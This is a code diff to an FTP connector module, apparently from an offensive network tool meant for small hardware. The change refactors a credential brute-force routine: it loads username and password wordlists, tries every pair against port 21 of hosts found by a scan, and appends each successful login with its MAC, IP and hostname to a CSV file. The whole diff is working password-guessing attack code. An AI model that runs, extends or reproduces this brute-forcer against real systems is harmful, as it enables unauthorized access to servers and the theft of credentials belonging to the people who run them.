@@ -9,6 +9,7 @@ from queue import Queue
 from shared import SharedData
 from logger import Logger
 from actions.connector_utils import CredentialChecker
+from actions.credential_engine import load_active_wordlists, run_credential_attempts
 
 logger = Logger(name="ftp_connector.py", level=logging.DEBUG)
 
@@ -81,16 +82,16 @@ class FTPConnector:
         # when an attack action actually runs (saves ~44 MB RSS; measured 111MB->67MB startup on this box).
         self.scan = None
 
-        self.users = open(shared_data.usersfile, "r").read().splitlines()
-        self.passwords = open(shared_data.passwordsfile, "r").read().splitlines()
+        self.users, self.passwords = load_active_wordlists(shared_data)
 
-        self.lock = threading.Lock()
+        self.lock = threading.RLock()
         self.ftpfile = shared_data.ftpfile
         if not os.path.exists(self.ftpfile):
             logger.info(f"File {self.ftpfile} does not exist. Creating...")
             with open(self.ftpfile, "w") as f:
                 f.write("MAC Address,IP Address,Hostname,User,Password,Port\n")
-        self.results = []  
+        self.results = []
+        self._pending_results = []
         self.queue = Queue()
         self.console = Console()
 
@@ -110,7 +111,7 @@ class FTPConnector:
         Attempts to connect to the FTP server using the provided username and password.
         """
         try:
-            conn = FTP()
+            conn = FTP(timeout=10)
             conn.connect(adresse_ip, 21)
             conn.login(user, password)
             conn.quit()
@@ -119,75 +120,56 @@ class FTPConnector:
         except Exception as e:
             return False
 
-    def worker(self, progress, task_id, success_flag):
-        """
-        Worker thread to process items in the queue.
-        """
-        while not self.queue.empty():
-            if self.shared_data.orchestrator_should_exit:
-                logger.info("Orchestrator exit signal received, stopping worker thread.")
-                break
-
-            adresse_ip, user, password, mac_address, hostname, port = self.queue.get()
-            if self.ftp_connect(adresse_ip, user, password):
-                with self.lock:
-                    self.results.append([mac_address, adresse_ip, hostname, user, password, port])
-                    logger.success(f"Found credentials for IP: {adresse_ip} | User: {user}")
-                    self.save_results()
-                    self.removeduplicates()
-                    success_flag[0] = True
-            self.queue.task_done()
-            progress.update(task_id, advance=1)
-
     def run_bruteforce(self, adresse_ip, port):
         self.load_scan_file()  # Reload the scan file to get the latest IPs and ports
 
-        mac_address = self.scan.loc[self.scan['IPs'] == adresse_ip, 'MAC Address'].values[0]
-        hostname = self.scan.loc[self.scan['IPs'] == adresse_ip, 'Hostnames'].values[0]
+        rows = self.scan[self.scan['IPs'] == adresse_ip]
+        if rows.empty:
+            logger.warning(f"IP {adresse_ip} not present in scan cache; skipping FTP bruteforce")
+            return False, []
+        mac_address = rows['MAC Address'].values[0]
+        hostname = rows['Hostnames'].values[0]
 
-        total_tasks = len(self.users) * len(self.passwords) + 1  # Include one for the anonymous attempt
-        
-        for user in self.users:
-            for password in self.passwords:
-                if self.shared_data.orchestrator_should_exit:
-                    logger.info("Orchestrator exit signal received, stopping bruteforce task addition.")
-                    return False, []
-                self.queue.put((adresse_ip, user, password, mac_address, hostname, port))
+        self.results = []
+        self._pending_results = []
+        self.users, self.passwords = load_active_wordlists(self.shared_data)
 
-        success_flag = [False]
-        threads = []
+        def on_success(user, password, detail):
+            entry = [mac_address, adresse_ip, hostname, user, password, port]
+            with self.lock:
+                self.results.append(entry)
+                self._pending_results.append(entry)
+                logger.success(f"Found credentials for IP: {adresse_ip} | User: {user}")
+                self.save_results()
+                self.removeduplicates()
 
-        with Progress(SpinnerColumn(), TextColumn("[progress.description]{task.description}"), BarColumn(), TextColumn("[progress.percentage]{task.percentage:>3.0f}%")) as progress:
-            task_id = progress.add_task("[cyan]Bruteforcing FTP...", total=total_tasks)
-
-            for _ in range(40):  # Adjust the number of threads based on the RPi Zero's capabilities
-                t = threading.Thread(target=self.worker, args=(progress, task_id, success_flag))
-                t.start()
-                threads.append(t)
-
-            while not self.queue.empty():
-                if self.shared_data.orchestrator_should_exit:
-                    logger.info("Orchestrator exit signal received, stopping bruteforce.")
-                    while not self.queue.empty():
-                        self.queue.get()
-                        self.queue.task_done()
-                    break
-
-            self.queue.join()
-
-            for t in threads:
-                t.join()
-
-        return success_flag[0], self.results  # Return True and the list of successes if at least one attempt was successful
+        result = run_credential_attempts(
+            self.shared_data,
+            "ftp",
+            adresse_ip,
+            self.users,
+            self.passwords,
+            lambda user, password: self.ftp_connect(adresse_ip, user, password),
+            on_success=on_success,
+            stop_on_first_success=False,
+            log=logger,
+        )
+        with self.lock:
+            self.save_results()
+            self.removeduplicates()
+            results = list(self.results)
+        return bool(result.get("success")), results
 
     def save_results(self):
         """
         Saves the results of successful FTP connections to a CSV file.
         """
         import pandas as pd  # lazy: keeps ~44MB pandas out of RAM until an attack action runs
-        df = pd.DataFrame(self.results, columns=['MAC Address', 'IP Address', 'Hostname', 'User', 'Password', 'Port'])
+        if not self._pending_results:
+            return
+        df = pd.DataFrame(self._pending_results, columns=['MAC Address', 'IP Address', 'Hostname', 'User', 'Password', 'Port'])
         df.to_csv(self.ftpfile, index=False, mode='a', header=not os.path.exists(self.ftpfile))
-        self.results = []  # Reset temporary results after saving
+        self._pending_results.clear()
 
     def removeduplicates(self):
         """
